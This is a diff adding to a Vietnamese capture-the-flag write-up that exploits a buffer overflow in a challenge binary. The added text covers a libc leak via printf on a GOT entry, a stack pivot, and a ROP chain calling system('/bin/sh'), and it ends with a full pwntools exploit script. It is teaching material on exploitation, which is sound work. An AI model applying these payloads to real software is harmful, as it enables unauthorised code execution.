@@ -1473,11 +1473,117 @@ Tìm các gadget cần thiết để khai thác:
 
 Bây giờ chúng ta có gadget `pop rdi` và PIE tắt nên có thể gọi hàm với tham số đầu điều khiển được.
 
-Nếu muốn leak libc thì ta chỉ cần gọi hàm `printf` với tham số đầu là vùng nhớ chứa địa chỉ libc bất kì.
+Nếu muốn leak libc thì ta chỉ cần gọi hàm `printf` với tham số đầu là vùng nhớ chứa địa chỉ libc bất kì. Có thể lấy trong bảng GOT.
 
+Bây giờ xem trong stack để tính offset đến saved rbp:
 
+<img width="944" height="577" alt="image" src="https://github.com/user-attachments/assets/e90c8ad1-e0dc-4915-9040-79bad654db33" />
 
+Trong lúc ta ghi đè saved rip thì chắc chắn sẽ phải ghi đè cả saved rbp. Ghi vào saved rbp địa chỉ hợp lệ với quyền `rw-` để sau khi leak libc thì stack pivot đến đó.
 
+Script:
+
+Lấy offset các gadget:
+
+```py
+pop_rdi=0x0000000000401186	# gadget
+ret=0x000000000040101a
+```
+
+Leak libc bằng hàm printf rồi quay lại `submit_application()` gọi read buffer overflow lần 2:
+
+```py
+payload=b'A'*80
+payload+=p64(exe.sym['review_records']+0x600)
+payload+=p64(pop_rdi) + p64(exe.got['__isoc99_scanf'])
+payload+=p64(ret)
+payload+=p64(exe.sym['printf'])
+payload+=p64(exe.sym['submit_application']+90)
+p.sendlineafter(b'choice>',b'4')
+p.sendafter(b'note>',payload)
+
+p.recvuntil(b'review.\n')
+libc_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=libc_leak-libc.sym['__isoc99_scanf']
+print(hex(libc.address))
+```
+
+Chuỗi ROPchain được thiết lập:
+
+<img width="942" height="376" alt="image" src="https://github.com/user-attachments/assets/4e7db403-eade-4f4a-8b8d-7f5e4bf316c6" />
+
+Tính được Libc base:
+
+<img width="483" height="145" alt="image" src="https://github.com/user-attachments/assets/f9384116-310a-4a91-8ced-8e43706967d1" />
+
+### 2. ROPchain system
+
+<img width="951" height="386" alt="image" src="https://github.com/user-attachments/assets/d3cedb9b-9ed9-4483-a890-9d4085b127b3" />
+
+Sau khi xong hàm `printf` thì chương trình chuyển hướng thực thi read lần 2.
+
+Bây giờ đã có libc base thì nhập ROPchain gọi system('/bin/sh') là xong.
+
+```py
+payload=b'A'*80
+payload+=p64(exe.sym['review_records']+0x600)
+payload+=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload+=p64(ret)
+payload+=p64(libc.sym['system'])
+p.send(payload)
+```
+
+Sau khi leave thì rsp bị đưa đến stack chứa ROPchain:
+
+<img width="945" height="517" alt="image" src="https://github.com/user-attachments/assets/bc445fe2-3687-4f44-98f3-207405182371" />
+
+# RESULT
+
+<img width="1901" height="287" alt="image" src="https://github.com/user-attachments/assets/f006e4f7-cb09-4363-89c6-66aed2dd1a61" />
+
+# Full Script:
+
+```py
+#!/usr/bin/env python3
+from pwn import *
+exe = ELF("./chall_patched")
+libc = ELF("./libc.so.6")
+ld = ELF("./ld-2.39.so")
+
+context.binary = exe
+
+p=process(exe.path)
+
+p.sendlineafter(b'choice>',b'1')
+p.sendlineafter(b'name>',b'a'*63)
+p.sendlineafter(b'ID>',b'b'*31)
+p.sendlineafter(b'>',str(2).encode())
+
+pop_rdi=0x0000000000401186
+ret=0x000000000040101a
+
+payload=b'A'*80
+payload+=p64(exe.sym['review_records']+0x600)
+payload+=p64(pop_rdi) + p64(exe.got['__isoc99_scanf'])
+payload+=p64(ret)
+payload+=p64(exe.sym['printf'])
+payload+=p64(exe.sym['submit_application']+90)
+p.sendlineafter(b'choice>',b'4')
+p.sendafter(b'note>',payload)
+p.recvuntil(b'review.\n')
+libc_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=libc_leak-libc.sym['__isoc99_scanf']
+print(hex(libc.address))
+
+payload=b'A'*80
+payload+=p64(exe.sym['review_records']+0x600)
+payload+=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload+=p64(ret)
+payload+=p64(libc.sym['system'])
+p.send(payload)
+
+p.interactive()
+```
 
 
 
